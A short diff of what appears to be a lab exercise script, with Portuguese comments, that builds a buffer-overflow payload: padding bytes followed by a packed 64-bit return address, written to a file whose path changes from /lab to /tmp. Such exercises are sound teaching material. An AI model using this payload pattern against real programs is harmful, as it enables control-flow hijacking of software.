@@ -6,6 +6,6 @@ tam_buf = 0          # encontre o tamanho do buffer
 payload = b"1\n" + b"A" * tam_buf + struct.pack("<Q", endereco) + b"\n"
          
          # altere o diretorio para o local
-with open("/lab/exploit-dmc", "wb") as file:
+with open("/tmp/exploit-dmc", "wb") as file:
     file.write(payload)
     
